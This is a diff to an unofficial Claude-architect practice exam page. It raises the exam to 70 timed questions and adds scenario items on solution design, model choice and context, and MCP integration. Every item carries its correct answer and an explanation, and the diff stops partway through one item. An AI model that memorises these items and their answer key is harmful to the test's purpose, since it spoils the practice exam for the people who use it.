@@ -3,13 +3,13 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>CCAR-P practice exam: free, timed, 30 questions · Cert Prep</title>
+<title>CCAR-P practice exam: free, timed, 70 questions · Cert Prep</title>
 <meta name="description" content="A free timed practice exam for CCAR-P with a breakdown by domain. Original questions, not real exam items. Independent; not affiliated with Anthropic.">
 <!-- sharing -->
 <link rel="canonical" href="https://certprep.cardzo.co.in/ccar-p/practice/mock-exam-player.html">
 <meta property="og:type" content="website">
 <meta property="og:site_name" content="Cert Prep">
-<meta property="og:title" content="CCAR-P practice mock exam: 30 questions, timed">
+<meta property="og:title" content="CCAR-P practice mock exam: 70 questions, timed">
 <meta property="og:description" content="A free timed practice exam for CCAR-P with a breakdown by domain. Original questions, not real exam items. Independent; not affiliated with Anthropic.">
 <meta property="og:url" content="https://certprep.cardzo.co.in/ccar-p/practice/mock-exam-player.html">
 <meta property="og:image" content="https://certprep.cardzo.co.in/og-image.png">
@@ -17,7 +17,7 @@
 <meta property="og:image:height" content="630">
 <meta property="og:image:alt" content="Prepare for your Claude certification: free lessons, exam traps and mock exams. Independent study material, not affiliated with Anthropic.">
 <meta name="twitter:card" content="summary_large_image">
-<meta name="twitter:title" content="CCAR-P practice mock exam: 30 questions, timed">
+<meta name="twitter:title" content="CCAR-P practice mock exam: 70 questions, timed">
 <meta name="twitter:description" content="A free timed practice exam for CCAR-P with a breakdown by domain. Original questions, not real exam items. Independent; not affiliated with Anthropic.">
 <meta name="twitter:image" content="https://certprep.cardzo.co.in/og-image.png">
 <!-- /sharing -->
@@ -204,7 +204,7 @@
   <div class="brand">CCAR-P Mock Exam<small>Unofficial practice exam</small></div>
   <div class="qpos" id="qpos"></div>
   <button class="hbtn" id="flagBtn">⚑ Flag for review</button>
-  <div id="timer">60:00</div>
+  <div id="timer">120:00</div>
   <div class="progress" id="progress" title="Questions answered"><i id="progressBar"></i></div>
 </header>
 
@@ -221,7 +221,7 @@
       </svg>
       <div>
         <h1>CCAR-P Mock Exam</h1>
-        <div class="sub" style="margin-bottom:12px">Claude Certified Architect – Professional · 30-question practice</div>
+        <div class="sub" style="margin-bottom:12px">Claude Certified Architect – Professional · 70-question practice</div>
         <div class="chips">
           <span class="chip hot">🎯 Exam-style scenarios</span>
           <span class="chip">⏱ Timed</span>
@@ -233,10 +233,10 @@
     <div class="start-grid">
     <div class="start-main">
     <div class="facts">
-      <div class="fact"><b>30</b><span>questions</span></div>
-      <div class="fact"><b>60:00</b><span>minutes</span></div>
+      <div class="fact"><b>70</b><span>questions</span></div>
+      <div class="fact"><b>120:00</b><span>minutes</span></div>
       <div class="fact"><b>7</b><span>domains</span></div>
-      <div class="fact"><b>2 min</b><span>per question</span></div>
+      <div class="fact"><b>1:43</b><span>per question</span></div>
     </div>
     <ul class="rules">
       <li>Click to select. Right-click or <b>abc̶</b> to strike out.</li>
@@ -310,7 +310,7 @@
 
 <script src="../../pulse.js?v=2026120701" defer></script>
 <script>
-/* 30 original questions — claude-certification-prep, ccar-p/practice/mock-exam.md
+/* 70 original questions — claude-certification-prep, ccar-p/practice/mock-exam.md
    (generated from one source, so letters here match the markdown answer key). */
 const Q = [
  {
@@ -374,6 +374,102 @@ const Q = [
   "e": "B meets the rule with the least hosting that the rule allows. The Agent SDK runs Claude Code as a subprocess, and Claude Code falls under ZDR when it uses API keys from a Commercial organisation that has a ZDR arrangement, as this firm's has; the firm accepts hosting and sandboxing, and a SessionStore keeps hour-long sessions alive across container restarts. A needs the least hosting, but Managed Agents keeps session transcripts until they are deleted and is not currently ZDR eligible, so it breaks the stated rule. C changes where the files and processes run, not the fact that conversation history and tool results reach the Managed Agents service, so its coverage is the same as A's. D is wrong twice: --bare ignores the subscription login, and ZDR coverage for Claude Code comes with Commercial organisation API keys, not personal subscription logins on laptops. (As of December 2026, check docs.claude.com.)"
  },
  {
+  "d": "Domain 1 · Solution design",
+  "s": "A card payments processor authorises about 2,400 transactions a second. Each fraud score must reach the card issuer within 25 milliseconds, or the payment is declined by default. Its gradient-boosted scoring model meets that deadline, but fraud analysts get each flag with no readable reason and spend about 6 minutes on each of 9,000 flags a day. In a pilot, the fastest Claude set-up the team measured returned a score in 380 ms at p95. Which design should the architect recommend?",
+  "o": [
+   "Replace the scoring model with the smallest Claude tier and a cached prompt, so that every score arrives with a reason",
+   "Keep the scoring model on the payment path, and have Claude write a plain reason beside each flag for the analysts",
+   "Score every transaction with Claude through the Message Batches API at half price, and reverse those it flags",
+   "Have Claude score each transaction and send every score to an analyst to approve before the payment goes through"
+  ],
+  "c": 1,
+  "e": "B is right. A 25-millisecond deadline on 2,400 events a second is not a job for a language model: the team's own pilot measured 380 ms at p95, fifteen times the budget. The scoring model stays on the payment path, and Claude works beside it where the pain is, writing a reason for each of the 9,000 daily flags so analysts spend less of their 6 minutes reconstructing it. A fails the deadline: caching and the smallest tier cannot turn 380 ms into 25 ms, and every late score becomes a declined payment. C takes scoring off the request path altogether; batch results can take up to 24 hours (as of December 2026, check docs.claude.com), long after each payment was authorised, so reversing them afterwards is fraud recovery, not prevention. D puts a person on every one of 2,400 transactions a second, which no team can staff, and it still misses the 25-millisecond deadline."
+ },
+ {
+  "d": "Domain 1 · Solution design",
+  "s": "The director of a regional museum trust asks the architect to 'use Claude to improve the visitor experience' and has £40,000 for the year. Asked what should change, she mentions ticket queues, a dated audio guide and slow replies to group-booking emails, but she cannot say which matters most or how success would be judged. The trust's board funds only proposals that state a measurable gain against a current figure. What should the architect do first?",
+  "o": [
+   "Build a prototype visitor assistant that covers tickets, tours and bookings, so the director sees what Claude can do",
+   "Run the candidate Claude tiers on a sample of past visitor emails, so the proposal can quote a tested model and cost",
+   "Draw the delegation map for the group-booking process, assigning each of its steps to Claude, staff or both",
+   "Agree with the director which one process is failing, the metric that shows it and today's figure for that metric"
+  ],
+  "c": 3,
+  "e": "D is right. The binding constraint is the board's rule: no proposal without a measurable gain against a current figure. Nothing can be designed, tested or priced until one failing process, its metric and its baseline are agreed, and the director cannot yet name any of them. A builds a broad assistant with no single success measure and no baseline, so it cannot pass the board even if visitors like it; start narrow instead. B evaluates models before anyone has said which task they must do, so the cost it quotes belongs to no agreed outcome. C is a sound step for later, but it assumes the booking emails are the problem; the director has named three candidates and ranked none, so mapping one of them first may spend the budget on the wrong process."
+ },
+ {
+  "d": "Domain 1 · Solution design",
+  "s": "A tenancy-advice charity reviews its draft architecture before launch. Its requirements: no tenant's name, address or date of birth may reach the model provider; replies cite only the charity's own guides; and every outbound reply passes a check against the charity's list of legal claims it must never make. The design places four components: (1) PII redaction at the output stage, after the model call; (2) retrieval of guide sections at context assembly; (3) the banned-claims check at the output stage; (4) capture of staff corrections at the feedback stage. Which placement must change?",
+  "o": [
+   "PII redaction: move it to the input stage, so names, addresses and birth dates are removed before the model call",
+   "Guide retrieval: move it to the output stage, so citations are attached after Claude has written its reply",
+   "Banned-claims check: move it into the system prompt, so Claude avoids those claims before it writes anything",
+   "Correction capture: move it to the delivery stage, so staff edits are recorded at the moment each reply is sent"
+  ],
+  "c": 0,
+  "e": "A is right. Redaction after the model call removes personal details from the reply, but by then the request has already carried them to the provider, which breaks the first requirement outright. Personal data is handled at input, before anything reaches a model. B would break the citation requirement: retrieval decides what Claude sees, so it belongs at context assembly, and citations stuck on afterwards no longer show which guide Claude actually used. C swaps an enforced check for an instruction; a prompt guides Claude but cannot guarantee that no banned claim goes out, so the check stays at the output stage. D moves a component that is already in the right place: correction capture feeds the next prompt change, which is the feedback stage's job, and no stated requirement is broken by where it sits now."
+ },
+ {
+  "d": "Domain 1 · Solution design",
+  "s": "A water utility's assistant issues goodwill credits of up to £25 through a credit tool after a supply interruption. The tool calls the billing API with a 10-second client timeout and three retries with backoff, and the billing API accepts an idempotency key. One account's log reads: '10:02:01 POST /credits acct 4471 £25, client timeout at 10 s; 10:02:13 retry 1, 201 Created'. The ledger holds two credits for that account, at 10:02:09 and 10:02:14. Finance found 212 double credits among about 30,000 last week. Retries must stay, because interruptions bring bursts of slow responses. Which change fixes the root cause?",
+  "o": [
+   "Raise the credit call's client timeout to 30 seconds, so that slow responses finish before any retry is sent",
+   "Remove retries from the credit call, and show the customer an error whenever the billing system responds slowly",
+   "Send one idempotency key per credit decision on every attempt, so billing applies a repeated request only once",
+   "Route every credit to a member of staff for approval, so that a person can spot a duplicate before it is issued"
+  ],
+  "c": 2,
+  "e": "C is right. The log shows the cause: the first request succeeded at 10:02:09 after the client had already given up, so the retry issued a second credit. Retries without idempotency repeat side effects. One key per credit decision, sent unchanged on every attempt, lets the billing API recognise the repeat and apply it once, while the retries that the stem requires stay in place. A only moves the line: a response slower than 30 seconds during a burst still triggers a retry and a duplicate, and every customer waits longer. B breaks the stated constraint that retries must stay, and turns slow moments into failed credits. D puts a person on about 30,000 credits a week to catch 212 duplicates, a cost far beyond the £25 at stake each time, and it treats the symptom while the retry path still duplicates."
+ },
+ {
+  "d": "Domain 1 · Solution design",
+  "s": "A research funder screens about 600 grant applications each round for undeclared conflicts of interest between applicants and named reviewers. Each check compares one application with the reviewer register against six written criteria, and no application depends on another. A missed conflict can void a funding decision; a false flag costs a programme officer about 10 minutes. Results are due within three days. In a trial, one Claude pass per application missed 7 of 120 known conflicts, and repeat runs missed different ones. Which pattern should the architect choose?",
+  "o": [
+   "An evaluator-optimizer loop in which a second call critiques each finding and sends it back until the critic agrees",
+   "An orchestrator that reads each application and decides which subtasks to create and which workers to give them",
+   "An autonomous agent with the register and web search that decides for itself how to investigate each application",
+   "Parallelisation by voting: run each check three times independently and flag the application if any run finds one"
+  ],
+  "c": 3,
+  "e": "D is right. The misses differ from run to run, so independent attempts catch what a single pass drops, and the costs are lopsided: a missed conflict can void a decision while a false flag costs 10 minutes, so flagging when any run finds a conflict is the right threshold. Three days is ample time for three runs of 600 checks. A cannot recover a miss: the critic reviews the findings that exist, and a conflict the first call never found produces nothing to critique. B pays for a central model to plan subtasks that are already known, the same six criteria on every application. C gives up the fixed, auditable path for a variable one on a task whose steps are written down, and costs more per application for no named gain."
+ },
+ {
+  "d": "Domain 1 · Solution design",
+  "s": "A veterinary group's staff assistant began with 7 appointment tools. After billing and clinical-records tools were added it has 33, and monitoring shows tool-selection accuracy falling from 97% to 82%, with 70% of wrong calls choosing a tool from another domain. Each request carries about 14,000 tokens of tool definitions. Records tools use credentials that only vets may hold, and the security review requires that a reception request can never reach them. Every request arrives tagged with the screen it came from: reception, accounts or clinical. Which change should the architect make?",
+  "o": [
+   "Split the assistant into three domain agents, each with a short tool list and its own credentials, by screen tag",
+   "Add a model call before each request that picks the eight most likely tools and passes only those to the assistant",
+   "Move the assistant to the largest model tier, so that it chooses more accurately among all 33 tools on each request",
+   "Rewrite all 33 tool descriptions with examples of when to use each, so that the assistant can tell the domains apart"
+  ],
+  "c": 0,
+  "e": "A is right. The tools fall into three distinct domains and most errors cross a domain boundary, which is the cue to split by specialism. Each domain agent sees a short list, so selection improves and each request carries fewer definitions; only the clinical agent holds records credentials, which meets the security requirement in code; and the screen tag lets code dispatch with no extra model call. B is a router call: it adds a model call to every request, and the assistant behind it still holds every tool and credential, so a misrouted or injected request can still reach records. C pays more on every request and leaves the sprawl and the shared credentials in place. D adds tokens to a list that is already 14,000 tokens long and still gives reception requests a path to records tools."
+ },
+ {
+  "d": "Domain 1 · Solution design",
+  "s": "A housing charity's board funded Claude this year for one stated pillar, productivity, measured as cases closed per caseworker per week (baseline 11). Three months after launch the architect has four observations. A night-time chat now answers tenants out of hours, a service the charity never had. Model cost per drafted letter is £0.03 against a budget of £0.10. Routine rent-statement requests are handled end to end by Claude with no caseworker. Caseworkers spend 40% less time drafting letters, but cases closed per caseworker per week are still 11. What should the architect report against the stated pillar?",
+  "o": [
+   "The pillar is met, because the night-time chat gives tenants a service that they could never use before",
+   "The pillar is met, because each drafted letter costs £0.03 in model calls against a budget of £0.10",
+   "The pillar is not yet realised: drafting time fell, but cases closed per caseworker are still at 11",
+   "The pillar is met, because Claude now handles routine rent statements end to end with no caseworker"
+  ],
+  "c": 2,
+  "e": "C is right. Productivity means people delivering more and better work, measured here as cases closed per caseworker, and that figure has not moved from its baseline of 11. The time saved on drafting is real but has not yet turned into output, so the honest report is that the pillar is unrealised and the next step is to find where the saved time goes. A describes a capability the charity never had, which is transformation, not productivity. B is solution cost: a good figure, but it measures what each letter costs, not what each caseworker delivers. D is Claude doing an existing process alone, which is efficiency; it removes work from caseworkers but says nothing about their output unless the closed-case figure rises."
+ },
+ {
+  "d": "Domain 1 · Solution design",
+  "s": "An Australian university wants Claude to draft replies to student enquiries while each student waits. Its privacy office's rule: student data must be processed in Australia. The university's systems already run in its own AWS account in the Sydney region, and its platform team is small. The team shortlists four set-ups. Which one meets the rule?",
+  "o": [
+   "The Claude API with inference_geo set on each request, so that inference stays in the university's own geography",
+   "Amazon Bedrock through a regional endpoint in the Sydney region, called from a Messages API loop in its account",
+   "Amazon Bedrock through its global endpoint, which picks the fastest available region for each student's request",
+   "Claude Platform on AWS, with its workspace created in the Sydney region of the university's own AWS account"
+  ],
+  "c": 1,
+  "e": "B is right. On Bedrock the endpoint sets where inference runs, and a regional endpoint uses only the region named, so Sydney keeps processing in Australia; a Messages API loop suits a short exchange while a student waits, and it runs in the AWS account the team already operates. A fails because inference_geo has only two values, us and global, so it cannot hold inference in Australia. C fails because the global endpoint routes across all available regions, which breaks the rule on the very first request sent abroad. D fails because Claude Platform on AWS is operated by Anthropic, not AWS, and the AWS region of its workspace does not pin where inference runs. (Surface behaviour as of December 2026, check docs.claude.com.)"
+ },
+ {
   "d": "Domain 2 · Models and context",
   "s": "An airport's lost-property service uses Claude to label about 25,000 found-item reports a day. The workload profile has three limits: at least 97% of labels correct on 800 past reports, every label (including any second attempt) within 3 seconds, and at most 0.15p per correct label. The team measured four set-ups. The fast, low-cost tier at high effort: 95.1%, 1.4 seconds, 0.06p. The balanced tier at low effort: 97.6%, 2.4 seconds, 0.22p. A cascade that sends every report to the fast tier and resends the 11% labelled with low confidence to the balanced tier: 97.4%, 2.8 seconds worst case, 0.08p. The heavyweight tier with fast mode: 98.2%, 2.9 seconds, 0.95p. Which set-up should the architect choose?",
   "o": [
@@ -420,6 +516,66 @@ const Q = [
   ],
   "c": 1,
   "e": "B is right. About 2 hours at low effort plus about 100 minutes for 300 flagged cases at high fits inside 6 hours, and every interacting case gets the level that met the accuracy bar, because the low-effort loop flags them all. Each high-effort request carries a short context of its own, and the main loop never switches level, so its cached prefix survives. A misses the deadline at about 9 hours, and max_tokens is a hard per-request cut-off, not a control for how much Claude thinks. C changes the top-level effort inside the cached conversation, which can invalidate all or part of the prompt cache on every switch; a per-message effort change where the model supports it, or a separate request, avoids that. D was not shown to meet the interaction requirement, and a low max_tokens truncates answers rather than making Claude think less."
+ },
+ {
+  "d": "Domain 2 · Models and context",
+  "s": "An accounts team uses Claude to extract supplier, date and amount from about 40,000 scanned invoices a month. Its cost ceiling is 2p per invoice, counting model cost plus clerk time to fix any error, which averages 40p per error. On 500 past invoices: fast tier, 0.2p an invoice, 88% correct; balanced tier, 0.9p, 99% correct; frontier tier, 3.4p, 99.6% correct. Nine in ten of the fast tier's errors are well-formed wrong amounts that pass every validation the team can write. Which choice should the architect make?",
+  "o": [
+   "The fast tier, because at 0.2p an invoice it has the lowest model price and leaves most of the ceiling unused",
+   "A cascade that sends each invoice to the fast tier and resends it to the balanced tier when validation fails",
+   "The frontier tier, because at 99.6% correct it makes the fewest errors and so needs the least clerk time",
+   "The balanced tier, because once the clerk's fixes are counted it costs least for each invoice it completes"
+  ],
+  "c": 3,
+  "e": "D is right. Count cost per completed task, not price per token. Fast: 0.2p plus 12% of 40p, about 5.0p an invoice. Balanced: 0.9p plus 1% of 40p, about 1.3p. Frontier: 3.4p plus 0.4% of 40p, about 3.6p. Only the balanced tier is under the 2p ceiling. A compares list price and ignores the clerk time that its 12% error rate buys, so it costs more than twice the ceiling. B needs a failure signal, and the stem says nine in ten fast-tier errors pass every validation, so most bad extractions are never resent; the cascade costs about 4.5p an invoice. C makes the fewest errors, but its model price alone is 3.4p, already above the 2p ceiling."
+ },
+ {
+  "d": "Domain 2 · Models and context",
+  "s": "A ferry operator's sailing-information assistant has a system prompt that grew over a year. Line 4 says: 'Keep every reply under 50 words, because it is shown in a small app panel.' Line 19, added later, says: 'When a customer asks about a cancelled sailing, list every alternative sailing that day with its time and port.' The panel scrolls, and customers rebook from these replies. On storm days there can be nine alternatives. Of 200 logged cancellation replies, 96 list every sailing at 90 to 140 words and 104 stop after two or three, and the same question gets both kinds on different runs. Which revision should the architect make?",
+  "o": [
+   "State that a cancellation reply lists every alternative sailing, even past 50 words, because customers rebook from it",
+   "Rewrite line 19 in capitals with MUST, so that the full list of alternative sailings always takes priority over length",
+   "Move both rules out of the system prompt into each user turn, so that Claude reads them beside the customer's question",
+   "Add three example replies, one listing every sailing and two that keep under 50 words, so Claude sees both behaviours"
+  ],
+  "c": 0,
+  "e": "A is right. The logs show two rules that cannot both hold for a storm-day question, and Claude settling the clash differently from run to run. The fix is to decide it in the prompt: one line that says which rule wins and gives the reason, which the stem supplies (the panel scrolls and customers rebook from the list). Retest ordinary replies afterwards to confirm they still keep under 50 words. B makes one side louder without saying when it wins, so the clash remains and capitals can make newer models overdo the rule. C moves standing rules out of the system prompt into every user turn, the wrong place for rules that apply every time, and the two rules still clash there. D encodes the contradiction in examples, showing Claude both behaviours for the same kind of question, which keeps the split alive."
+ },
+ {
+  "d": "Domain 2 · Models and context",
+  "s": "A county council labels about 3,000 planning-consultation comments a week into five categories defined in the prompt, using a zero-shot prompt with structured outputs on the balanced tier. Accuracy on 600 labelled comments is 93% against a bar of 97%, and every response parses. Of the 42 errors, 35 swap 'Objection' and 'Concern': comments that criticise a scheme without asking for it to be refused are 'Concern' under the planning team's rules. Labels feed a weekly report, so speed does not matter, but the budget allows little extra output per comment. Which change should the architect try first?",
+  "o": [
+   "Ask Claude to reason step by step before each label, so that it weighs every comment against all five definitions",
+   "Move the labelling to the heavyweight tier, so that a more capable model separates Objection from Concern",
+   "Add three to five examples in the cached prefix, including near-miss pairs from both sides of the Objection line",
+   "Tighten the JSON schema so that the label field is an enum of the five categories, with a description for each"
+  ],
+  "c": 2,
+  "e": "C is right. The failure is a blurred boundary between two neighbouring labels, which is exactly what examples teach and a description cannot: pairs that sit just either side of the line show where the planning team draws it. Examples cost input tokens, and in the cached prefix they are read at the cache price, so they fit a budget that allows little extra output. A buys output tokens on every comment for a failure that is not multi-step reasoning, against the stated output budget. B raises the price of every request before the cheaper rungs of the ladder have been tried. D fixes format, but every response already parses and the labels are already valid categories; the errors are the wrong valid label."
+ },
+ {
+  "d": "Domain 2 · Models and context",
+  "s": "A water company's engineers ask a Claude assistant about leak reports. A week of logged usage shows an average request of 68,000 input tokens against the team's budget of 45,000: tool definitions 12,000 (36 tools), system prompt 4,000, the full network maintenance manual 38,000, conversation and tool results 13,000, and the new message 1,000. In 300 logged questions, answers drew only on the manual's valve and pressure chapters, about 7,000 tokens, plus the odd section the lookup tool could fetch. Prompt caching is already on for the tools, system prompt and manual. Which change brings requests under budget without losing what engineers use?",
+  "o": [
+   "Load tool definitions on demand with the tool search tool, so that each request carries only the tools it needs",
+   "Send only the valve and pressure chapters, and let Claude fetch any other section through the lookup tool",
+   "Move the manual behind a 1-hour cache breakpoint, so that later requests read it from the cache at a lower price",
+   "Cut the manual to its first 7,000 tokens, so that its share of each request matches the chapters in use"
+  ],
+  "c": 1,
+  "e": "B is right. Curation removes about 31,000 tokens the questions never use, taking the average request from 68,000 to about 37,000, inside the 45,000 budget, and the lookup tool still fetches any other section on the rare occasion it is needed. A is a real tactic for long tool lists, but even if it removed nearly all 12,000 tokens of definitions the request would stay near 57,000, over budget. C changes what the manual costs, not how much of the window it fills: cached tokens still count towards the request, so the average stays at 68,000. D is truncation: the first 7,000 tokens are whatever the manual opens with, not the valve and pressure chapters, so it drops exactly what engineers use and nothing shows the loss."
+ },
+ {
+  "d": "Domain 2 · Models and context",
+  "s": "A housing repairs contact centre runs a Claude assistant that agents chat with back and forth all shift, and each reply must arrive within 4 seconds. The conversation uses server-side compaction triggered when the context passes a token threshold. Monitoring shows 97% of replies within 3 seconds, but about one reply in 60 takes 20 to 30 seconds, and it is always the reply whose request crossed the threshold. Tool results make up under 5% of the context. Which change should the architect make?",
+  "o": [
+   "Raise the compaction threshold, so that the summary is written less often and fewer replies are held up by it",
+   "Replace compaction with context editing that clears old tool results once the context passes a threshold",
+   "Move the assistant to a model with a larger context window, so that the conversation never needs to compact",
+   "Switch to on-demand compaction that the application requests in the background, between the agent's replies"
+  ],
+  "c": 3,
+  "e": "D is right. With threshold compaction the summary is written inside the request that crosses the threshold, so that reply waits for it; the monitoring shows exactly that. On-demand compaction lets the application ask for the summary in the background while the chat goes on, so no reply waits (compaction is in beta as of December 2026, check docs.claude.com). A only spaces the slow replies out: each one that triggers the summary still takes 20 to 30 seconds against a 4-second limit, and a longer context lowers recall meanwhile. B clears tool results, which are under 5% of the context, so the back-and-forth text keeps growing and the session still outgrows its window. C cannot help: the current tiers share one window size, and a bigger window only delays the same summary while each request grows more costly."
  },
  {
   "d": "Domain 3 · Integration",
@@ -494,6 +650,114 @@ const Q = [
   "e": "A fits each constraint. Many people on two clients, each signing in as themselves, points to one remote server over Streamable HTTP with OAuth, which keeps the asset system's credentials on the server. State across calls travels as a handle (the work-order ID) in tool arguments, and the server checks it belongs to the signed-in engineer, because anyone who obtains an ID can send it. The job uses --bare so it runs no project hooks and connects no .mcp.json servers from a repository others can change, adds only the asset server with --mcp-config, and carries its own token because a -p run cannot complete an OAuth sign-in. B puts the key on every laptop, so nobody signs in as themselves, and running without --bare connects whatever .mcp.json lists, unasked. C relies on protocol sessions and the Mcp-Session-Id header, which the 2026-07-28 MCP specification removed (as of December 2026, check docs.claude.com), and running without --bare executes the repository's hooks. D hands a fixed operation to an agent, adding tokens and latency, loses state on every fresh call, and commits a credential where anyone with the repository can read it."
  },
  {
+  "d": "Domain 3 · Integration",
+  "s": "A county council's planning helpdesk assistant connects to seven MCP servers and loads all 212 of their tools on every request. The request log shows 61,400 input tokens in the window before the resident's first message, and an evaluation finds the right tool chosen in 81% of cases. Over four weeks, 92% of messages used only four tools: application_status, comment_submit, appointment_book and fee_lookup. The council's target is that at least 90% of answers arrive within 3.5 seconds and every answer within 6 seconds. A request with no extra turn takes 2.8 seconds, and a tool search turn adds about 1.4 seconds. Two more servers join next year. Which loading strategy should the architect specify?",
+  "o": [
+   "Keep all 212 tools loaded and put a cache breakpoint after the last definition, so that every later request reads the definitions at a tenth of the price",
+   "Keep the four everyday tools loaded and cached, and defer the other 208 behind tool search, leaving the tool search tool itself non-deferred",
+   "Defer all 212 tools behind tool search, so that every request starts from the smallest possible context and loads only the tools it finds",
+   "Cap the assistant at the 40 tools used most often and remove the rest, so that tool choice stays accurate and the window stays small"
+  ],
+  "c": 1,
+  "e": "B is the hybrid the evidence points to. Four tools serve 92% of messages, so they belong in a small cached core that needs no search turn: those answers take 2.8 seconds, which meets the 90% target. The rare messages pay one search turn, about 4.2 seconds, inside the 6-second ceiling. The window falls from 61,400 tokens to the core plus the search tool, and Claude picks from a handful of tools rather than 212, which addresses the 81% selection rate. The two new servers simply join the deferred tail. Tool search needs at least one non-deferred tool, normally the search tool itself (as of December 2026, check docs.claude.com). A lowers the price of the definitions but not their size: all 61,400 tokens still sit in the window and Claude still chooses among 212 tools, so the 81% does not improve. C sends 92% of messages through a search turn, so they take about 4.2 seconds and the 90%-within-3.5-seconds target fails; Anthropic advises keeping the 3 to 5 most used tools non-deferred. D keeps the window small by dropping 172 tools that residents sometimes need, and a permanent cap contradicts the stated plan to add two more servers; discovery lets the surface grow while each request loads only what it uses."
+ },
+ {
+  "d": "Domain 3 · Integration",
+  "s": "A garden-centre chain's customer assistant keeps three order tools loaded (3,000 tokens) and defers 140 tools from five MCP servers (44,000 tokens) behind the natural-language (BM25) variant of tool search. The product owner requires every request to start with under 8,000 tokens of tool definitions. The discovery log shows that when customers ask about 'points', 'card balance' or 'rewards', search returns gift-voucher and payment tools. The loyalty server's 22 tools (9,500 tokens), named lp_get_bal, lp_hist and lp_adj with descriptions such as 'LP balance query', are found in only 11% of those conversations. Which change should the team make?",
+  "o": [
+   "Take the loyalty server's 22 tools out of deferral and load them with the order tools, so that Claude can call them without searching first",
+   "Load the whole catalogue up front for any conversation that mentions loyalty, and keep tool search for every other conversation",
+   "Switch to the regex variant of tool search, so that Claude matches tool names with patterns instead of natural-language queries",
+   "Rename the loyalty tools with a loyalty_ prefix and rewrite their descriptions in customers' words: points, card balance, rewards"
+  ],
+  "c": 3,
+  "e": "D fixes the cause the log shows. Tool search matches names, descriptions and argument names and descriptions (as of December 2026, check docs.claude.com), and the loyalty tools carry none of the words customers use. A shared service prefix lets one search find the group, and descriptions written in customers' words let the BM25 query match them. Then keep monitoring which tools Claude discovers. A puts 9,500 tokens of loyalty tools on every request; with the 3,000-token core that is 12,500 tokens, which breaks the 8,000-token requirement, and it promotes rarely used tools into the core. B returns to loading 47,000 tokens of definitions for a whole class of conversations, breaking the same limit and degrading tool choice, when the problem is findability, not deferral. C changes how Claude writes its query but not what it searches: a pattern for 'points' or 'balance' still cannot match 'lp_get_bal' or 'LP balance query' reliably, so the miss remains."
+ },
+ {
+  "d": "Domain 3 · Integration",
+  "s": "A housing-repair contractor is launching a tenant assistant that will take about 40,000 messages a day through web chat and SMS, in English and Welsh. The platform team has a two-week sprint and wants to begin by wiring telemetry export into every component and building dashboards. The operations director has ruled that on-call staff will be paged only for problems that threaten what tenants were promised. Last year's pilot paged the team about 60 times a week on thresholds that nobody could justify, and half of its wrong answers were in Welsh SMS. What should the team do first?",
+  "o": [
+   "Agree quality and latency indicators sliced by channel and language, then set SLOs and error budgets with the service owner",
+   "Turn on full trace export for every component with all content fields, so that any indicator chosen later can be computed",
+   "Build uptime, error-rate and p95 latency dashboards, then set each threshold at a round figure above the levels seen in week one",
+   "Write runbooks for the failure modes seen in the pilot, then add an alert for each one so on-call staff know what to do when paged"
+  ],
+  "c": 0,
+  "e": "A comes first. The director's rule says pages must track threats to what tenants were promised, and only an SLO with an error budget defines that promise in numbers: alerts then fire when the budget burns fast, not on arbitrary thresholds. Slicing by channel and language matters because the pilot's failures clustered in Welsh SMS, which a blended total would hide. The indicators and budgets then tell the team which trace fields and counts to instrument; dashboards, thresholds and runbooks follow. This order is general reliability-engineering practice rather than Anthropic guidance. B is instrumentation before targets: it records everything, at a cost and with tenants' personal data, and still gives no basis for deciding what deserves a page. C repeats the pilot's mistake: round-number thresholds with no target behind them, and dashboards that show the service running, not whether answers are right. D writes runbooks and alerts per failure mode before agreeing what matters, so it pages on known symptoms regardless of whether a promise is at risk and misses new kinds of failure."
+ },
+ {
+  "d": "Domain 3 · Integration",
+  "s": "An airport's passenger assistant runs a lead agent that hands baggage questions to a subagent, which calls a bag-tracking tool. After a weekend, complaints rose about bags reported as delivered that were still in the reclaim hall. The team pulled the records for 50 of those conversations. Lead-agent logs carry a corr_id; subagent and tool logs carry their own run_id and no corr_id; no record holds the prompt version or the model id. Engineers cannot tell which tool result fed which answer, and a prompt edit and a model upgrade both shipped on the Friday. Which change closes the gap so that the next incident can be diagnosed from the records?",
+  "o": [
+   "Re-run each of the 50 conversations several times against the current system, and compare the answers with the tool's current bag status",
+   "Raise the share of requests kept as full traces from 1% to 20%, so that engineers have many more complete records of the subagent to search",
+   "Pass the lead agent's correlation id into the subagent and every tool call, and record the prompt version and model id on each step",
+   "Add an LLM judge that scores a weekly sample of baggage answers against a rubric, with an alert when the share of poor answers rises"
+  ],
+  "c": 2,
+  "e": "C closes the recording gap the evidence shows. The steps of one request cannot be joined because the subagent and tool logs never receive the correlation id, and the two Friday changes cannot be told apart because no step records the prompt version or model id. Propagating one id through every step and stamping each with the version and model turns the scattered logs into one trace per request, so engineers can see which tool result produced each wrong answer and which change was live. A is debugging by anecdote: agents are non-deterministic and the bag statuses have moved on, so a re-run says nothing about why the original answers failed. B keeps more records of the same broken kind; without a shared id, twenty times as many unjoined logs still cannot be stitched into a request. D is a useful monitor that might have spotted the failure sooner, but the stem asks for diagnosis from records, and a judge's score does not say which step or which change caused it."
+ },
+ {
+  "d": "Domain 3 · Integration",
+  "s": "A water company is building one retrieval index for its engineering assistant over four sources: 3,200 Python and SQL files from its telemetry platform; 48,000 asset records, one per pump or valve, each under 120 tokens; 600 maintenance standards produced from one controlled template, with numbered sections and tables; and 9,000 pages of scanned contractor reports with no consistent headings. Every source is now cut into fixed 800-token chunks with 100-token overlap. On a labelled question set, recall@20 is 0.94 for the reports, 0.58 for code, 0.61 for asset records and 0.72 for the standards. Which chunking plan should the team adopt?",
+  "o": [
+   "Split all four sources at semantic boundaries found by sentence-embedding similarity, so that each chunk holds one topic whatever its source",
+   "Code by function or class with its file path, one asset record per chunk, standards by numbered section, reports kept at fixed size",
+   "Keep fixed 800-token chunks for every source but double the overlap to 200 tokens, so that fewer functions and records are cut in two",
+   "Code by whole file, asset records grouped into 800-token chunks by site, standards by section, and the reports split at each page break"
+  ],
+  "c": 1,
